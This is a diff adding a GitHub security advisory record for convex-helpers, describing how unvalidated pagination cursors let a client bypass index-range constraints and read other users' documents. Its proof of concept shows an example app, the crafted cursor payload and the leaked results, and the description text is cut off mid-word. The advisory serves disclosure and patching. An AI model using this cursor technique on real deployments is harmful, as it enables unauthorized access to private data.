@@ -1,0 +1,70 @@
+{
+ "affected": [],
+ "aliases": [],
+ "cvss": [
+  {
+   "assigner": "GitHub (GHSA)",
+   "baseScore": 8.8,
+   "severity": null,
+   "type": "Secondary",
+   "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:H/VI:L/VA:N/SC:N/SI:N/SA:N",
+   "version": "4.0"
+  }
+ ],
+ "cwe": [
+  "CWE-20",
+  "CWE-639"
+ ],
+ "description_official": "## Summary\n\nIn `convex-helpers` before 0.1.127, the `paginate()` method of the [`stream` helper](https://github.com/get-convex/convex-helpers/blob/main/packages/convex-helpers/README.md#composable-querystreams) (`convex-helpers/server/stream`) and the [`paginator` helper](https://github.com/get-convex/convex-helpers/blob/main/packages/convex-helpers/README.md#manual-pagination) (`convex-helpers/server/pagination`) may not validate the `cursor` / `endCursor` it receives against the index range the query was declared with.\n\nWhen such a cursor falls outside the declared range (for example `q.eq(\"userId\", …)`), the helper may execute queries that escape that range.\n\nThese cursors are plain JSON-encoded index keys, so a client can supply one that was issued for a different query, or craft one by hand.\n\nWe rolled out a temporary server-side fix to all Convex cloud deployments that applies the fix at runtime. **We strongly recommend that all users of convex-helpers update to `convex-helpers@0.1.127` (or newer).**\n\n## Proof of concept\n\nThis is a minimal application that reproduces the issue:\n\n```ts\n// convex/schema.ts\nimport { defineSchema, defineTable } from \"convex/server\";\nimport { v } from \"convex/values\";\n\nexport default defineSchema({\n  users: defineTable({ /* … */ }),\n  documents: defineTable({\n    userId: v.id(\"users\"),\n    title: v.string(),\n  }).index(\"by_user\", [\"userId\"]),\n});\n```\n\n```ts\n// convex/documents.ts\nimport { query } from \"./_generated/server\";\nimport { paginationOptsValidator } from \"convex/server\";\nimport { getAuthUserId } from \"@convex-dev/auth/server\";\nimport { stream } from \"convex-helpers/server/stream\"; // or `paginator` from \"convex-helpers/server/pagination\"\nimport schema from \"./schema\";\n\n// Lists the signed-in user's own documents. The only client-controlled input\n// is `paginationOpts`; the index range is what scopes the result to the caller.\nexport const getMyDocuments = query({\n  args: { paginationOpts: paginationOptsValidator },\n  handler: async (ctx, { paginationOpts }) => {\n    const userId = await getAuthUserId(ctx);\n    if (userId === null) {\n      throw new Error(\"Not signed in\");\n    }\n\n    return stream(ctx.db, schema)\n      .query(\"documents\")\n      .withIndex(\"by_user\", (q) => q.eq(\"userId\", userId))\n      .paginate(paginationOpts);\n  },\n});\n```\n\nAn attacker can read documents belonging to another user by calling `api.documents.getMyDocuments` with the following arguments:\n\n```json\n{\n  \"paginationOpts\": {\n    \"numItems\": 100,\n    \"cursor\": \"[\\\"< user ID of another user >\\\", 0]\"\n  }\n}\n```\n\nWith `convex-helpers@0.1.126`, the returned page contains the other user's documents, even though the query is bound to the attacker's own `userId`:\n\n```json\n{\n  \"page\": [\n    {\n      \"_id\": \"k57c2x9hq4m8nd3wz1pjy6gbt7fae8vr\",\n      \"_creationTime\": 1791427164289,\n      \"userId\": \"jd7f3k2m9pq1rs4tuv6wx8yz0abcde5f\",\n      \"title\": \"Alice’s first document\"\n    },\n    {\n      \"_id\": \"k57h8n2qw4e6rt9yu1io3pa5sd7fg0hj\",\n      \"_creationTime\": 1791427164289.001,\n      \"userId\": \"jd7f3k2m9pq1rs4tuv6wx8yz0abcde5f\",\n      \"title\": \"Alice’s second document\"\n    }\n  ],\n  \"isDone\": true,\n  \"continueCursor\": \"[]\"\n}\n```\n\nWith `convex-helpers@0.1.127`, the same call returns:\n\n```json\n{\n  \"page\": [],\n  \"isDone\": true,\n  \"continueCursor\": \"[]\"\n}\n```\n\nNote that in practice, the attacker does not need to know any valid ID. The cursor is just an index key, so any value works as a starting point: `[]` starts at the beginning of the index, and a made-up or non-existent value starts at whatever position it would sort to. Indexes on all kinds of [Convex values](https://docs.convex.dev/api/modules/values) are affected, not only IDs.\n\n## Details\n\nThe `stream` and `paginator` helpers paginate by turning the cursor into a bound on the index range and intersecting it with the range the query declared. The bug was in that intersection: the code assumed the cursor always lies inside the declared range, and when it did not, the resultin",
+ "exploitation": {
+  "publicExploit": false
+ },
+ "ghsa_severity": "HIGH",
+ "id": "GHSA-g5c8-w9fp-h5vm",
+ "lastModified": "2026-12-11T22:28:22Z",
+ "packages": [
+  {
+   "ecosystem": "npm",
+   "name": "convex-helpers",
+   "patched": "0.1.127",
+   "vulnerable": ">= 0.1.64, < 0.1.127"
+  }
+ ],
+ "published": "2026-12-11T22:28:20Z",
+ "references": [
+  {
+   "kind": "analysis",
+   "tags": [],
+   "url": "https://github.com/get-convex/convex-helpers/security/advisories/GHSA-g5c8-w9fp-h5vm"
+  },
+  {
+   "kind": "analysis",
+   "tags": [],
+   "url": "https://github.com/convex/convex-helpers/pull/1017"
+  },
+  {
+   "kind": "analysis",
+   "tags": [],
+   "url": "https://github.com/convex/convex-helpers/commit/b4007730e114096188e531a7e2ff8a6b2b0d7de7"
+  },
+  {
+   "kind": "analysis",
+   "tags": [],
+   "url": "https://github.com/convex/convex-helpers/releases/tag/npm/0.1.127"
+  },
+  {
+   "kind": "analysis",
+   "tags": [],
+   "url": "https://github.com/advisories/GHSA-g5c8-w9fp-h5vm"
+  }
+ ],
+ "sources": [
+  {
+   "kind": "official",
+   "license": "CC-BY-4.0",
+   "name": "GitHub Advisory Database",
+   "url": "https://github.com/advisories/GHSA-g5c8-w9fp-h5vm"
+  }
+ ],
+ "title": "convex-helpers stream and paginator cursors can bypass index range constraints"
+}
